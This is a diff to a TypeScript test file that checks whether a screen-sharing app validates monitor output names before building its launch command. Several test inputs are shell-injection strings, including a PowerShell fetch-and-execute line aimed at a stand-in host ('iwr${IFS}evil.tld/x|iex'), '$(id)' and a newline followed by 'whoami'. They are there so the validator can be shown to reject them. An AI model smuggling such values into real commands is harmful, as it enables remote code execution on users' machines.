@@ -1,7 +1,7 @@
 import { describe, expect, it } from "vitest";
 import type { MemberId } from "../src/shared/protocol.ts";
 import { Draw, colorFor, encodeDraw, type DrawMessage } from "../src/web/rtc/draw.ts";
-import { GLASS_BUFFER, GLASS_PORT, GLASS_QUEUE_LIMIT, GLASS_VERSION, Glass, MAX_GLASS_FRAME, glassCommand, onWindows } from "../src/web/rtc/glass.ts";
+import { GLASS_BUFFER, GLASS_PORT, GLASS_QUEUE_LIMIT, GLASS_VERSION, Glass, MAX_GLASS_FRAME, glassCommand, glassOutputName, onWindows, validGlassOutputName } from "../src/web/rtc/glass.ts";
 
 const me = "sharermem1" as MemberId;
 const bob = "bobmember01" as MemberId;
@@ -450,11 +450,23 @@ describe("Glass", () => {
     expect(timers).toHaveLength(0);
   });
 
-  it("explains a share the app can't place", () => {
+  it("explains a share the app can't place and drops invalid monitor entries", () => {
     const { glass, last } = setup();
     glass.update(screen(STREAM, { displaySurface: "monitor", width: 1920, height: 1080 }), me);
     last().accept();
-    last().receive({ t: "status", gen: 1, output: null, why: "no-match", outputs: ["DP-2 3440x1440", 7] });
+    last().receive({
+      t: "status",
+      gen: 1,
+      output: null,
+      why: "no-match",
+      outputs: [
+        "DP-2 3440x1440",
+        "DISPLAY1;iwr${IFS}evil.tld/x|iex 1920x1080",
+        "DISPLAY2 ;whoami",
+        `${"A".repeat(65)} 1920x1080`,
+        7,
+      ],
+    });
     expect(glass.state).toEqual({ k: "unplaced", why: "no-match", share: "1920×1080", outputs: ["DP-2 3440x1440"] });
   });
 
@@ -471,11 +483,37 @@ describe("Glass", () => {
     expect(socket.closed).toBe(true);
   });
 
-  it("builds the command to start the app", () => {
+  it("builds the command to start the app and omits invalid monitor names", () => {
     expect(glassCommand("https://streamroom.example")).toBe("streamroom-glass --origin https://streamroom.example");
     expect(glassCommand("http://localhost:5173", "DP-1")).toBe("streamroom-glass --origin http://localhost:5173 --output DP-1");
     expect(glassCommand("https://streamroom.example", undefined, true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example");
     expect(glassCommand("https://streamroom.example", "DISPLAY2", true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example --output DISPLAY2");
+    expect(glassCommand("https://streamroom.example", "eDP_1.0")).toBe("streamroom-glass --origin https://streamroom.example --output eDP_1.0");
+    // Shell metacharacters, whitespace, control chars, and overlong names are omitted.
+    expect(glassCommand("https://streamroom.example", "DISPLAY1;iwr${IFS}evil.tld/x|iex", true)).toBe(".\\streamroom-glass.exe --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1 $(id)")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1\nwhoami")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "DP-1\"")).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "A".repeat(65))).toBe("streamroom-glass --origin https://streamroom.example");
+    expect(glassCommand("https://streamroom.example", "A".repeat(64))).toBe(`streamroom-glass --origin https://streamroom.example --output ${"A".repeat(64)}`);
+    expect(glassCommand("https://streamroom.example", "")).toBe("streamroom-glass --origin https://streamroom.example");
+  });
+
+  it("validates Glass status output names and entries", () => {
+    expect(validGlassOutputName("DP-1")).toBe(true);
+    expect(validGlassOutputName("HDMI-A-1")).toBe(true);
+    expect(validGlassOutputName("DISPLAY1")).toBe(true);
+    expect(validGlassOutputName("eDP_1.2")).toBe(true);
+    expect(validGlassOutputName("")).toBe(false);
+    expect(validGlassOutputName("A".repeat(65))).toBe(false);
+    expect(validGlassOutputName("DP-1;rm")).toBe(false);
+    expect(validGlassOutputName("DP-1 1920x1080")).toBe(false);
+    expect(glassOutputName("DISPLAY1 1920×1080")).toBe("DISPLAY1");
+    expect(glassOutputName("DP-2 3440x1440")).toBe("DP-2");
+    expect(glassOutputName("DP-1")).toBe("DP-1");
+    expect(glassOutputName("DISPLAY1;iwr${IFS}evil.tld/x|iex 1920x1080")).toBeUndefined();
+    expect(glassOutputName("DISPLAY1 ;evil")).toBeUndefined();
+    expect(glassOutputName(undefined)).toBeUndefined();
   });
 
   it("tells Windows from other systems by the most direct hint the browser gives", () => {
